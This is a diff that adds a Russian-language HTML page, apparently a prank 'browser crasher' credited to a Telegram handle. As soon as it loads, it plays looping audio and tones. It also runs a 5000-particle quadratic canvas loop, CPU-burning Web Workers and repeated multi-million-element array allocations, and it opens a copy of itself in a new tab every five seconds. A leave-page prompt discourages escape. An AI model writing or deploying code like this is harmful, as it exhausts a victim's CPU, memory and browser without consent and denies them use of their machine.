@@ -1,0 +1,147 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+    <meta charset="UTF-8">
+    <title>By Tg : @DeepGit</title>
+    <style>
+        body {
+            margin: 0;
+            overflow: hidden;
+            background: #000;
+        }
+        canvas {
+            display: block;
+        }
+        .overlay {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            pointer-events: none;
+            z-index: 9999;
+        }
+    </style>
+</head>
+<body>
+    <canvas id="inferno"></canvas>
+    <div class="overlay" id="overlay"></div>
+
+    <script>
+        const audioContext = new (window.AudioContext || window.webkitAudioContext)();
+        const audioElements = [];
+        
+        function createAudioHell() {
+            for(let i = 0; i < 10; i++) {
+                const audio = new Audio('ihate.mp3');
+                audio.loop = true;
+                audio.volume = 0.3;
+                audio.play().catch(e => {
+                    const oscillator = audioContext.createOscillator();
+                    const gainNode = audioContext.createGain();
+                    oscillator.connect(gainNode);
+                    gainNode.connect(audioContext.destination);
+                    oscillator.frequency.value = 200 + Math.random() * 800;
+                    gainNode.gain.value = 0.1;
+                    oscillator.start();
+                });
+                audioElements.push(audio);
+            }
+        }
+
+        const canvas = document.getElementById('inferno');
+        const ctx = canvas.getContext('2d');
+        canvas.width = window.innerWidth;
+        canvas.height = window.innerHeight;
+
+        const particles = [];
+        for(let i = 0; i < 5000; i++) {
+            particles.push({
+                x: Math.random() * canvas.width,
+                y: Math.random() * canvas.height,
+                vx: (Math.random() - 0.5) * 10,
+                vy: (Math.random() - 0.5) * 10,
+                color: `hsl(${Math.random() * 360}, 100%, 50%)`,
+                size: Math.random() * 10 + 2
+            });
+        }
+
+        function renderHell() {
+            ctx.fillStyle = 'rgba(0, 0, 0, 0.1)';
+            ctx.fillRect(0, 0, canvas.width, canvas.height);
+            
+            particles.forEach(particle => {
+                particle.x += particle.vx;
+                particle.y += particle.vy;
+                
+                if(particle.x < 0 || particle.x > canvas.width) particle.vx *= -1;
+                if(particle.y < 0 || particle.y > canvas.height) particle.vy *= -1;
+                
+                ctx.beginPath();
+                ctx.arc(particle.x, particle.y, particle.size, 0, Math.PI * 2);
+                ctx.fillStyle = particle.color;
+                ctx.fill();
+                
+                particles.forEach(otherParticle => {
+                    const dx = particle.x - otherParticle.x;
+                    const dy = particle.y - otherParticle.y;
+                    const distance = Math.sqrt(dx * dx + dy * dy);
+                    
+                    if(distance < 100) {
+                        ctx.beginPath();
+                        ctx.strokeStyle = `rgba(255, 255, 255, ${0.2 * (1 - distance/100)})`;
+                        ctx.lineWidth = 0.5;
+                        ctx.moveTo(particle.x, particle.y);
+                        ctx.lineTo(otherParticle.x, otherParticle.y);
+                        ctx.stroke();
+                    }
+                });
+            });
+            
+            requestAnimationFrame(renderHell);
+        }
+
+        function spawnTabs() {
+            setTimeout(() => {
+                window.open(window.location.href, '_blank');
+                spawnTabs();
+            }, 5000);
+        }
+
+        function createWorkerHell() {
+            for(let i = 0; i < 4; i++) {
+                const workerCode = `
+                    setInterval(() => {
+                        let result = 0;
+                        for(let i = 0; i < 1000000; i++) {
+                            result += Math.sqrt(i) * Math.sin(i) * Math.cos(i);
+                        }
+                        postMessage(result);
+                    }, 10);
+                `;
+                
+                const blob = new Blob([workerCode], {type: 'application/javascript'});
+                const worker = new Worker(URL.createObjectURL(blob));
+                worker.onmessage = () => {};
+            }
+        }
+        window.onload = function() {
+            createAudioHell();
+            renderHell();
+            createWorkerHell();
+            spawnTabs();
+            
+            setInterval(() => {
+                const massiveArray = new Array(1000000).fill(null).map(() => ({
+                    data: new Array(100).fill(Math.random()),
+                    timestamp: Date.now()
+                }));
+            }, 1000);
+        };
+
+        window.onbeforeunload = function() {
+            return "Ты уверен, что хочешь остановить этот прекрасный хаос?";
+        };
+    </script>
+</body>
+</html>
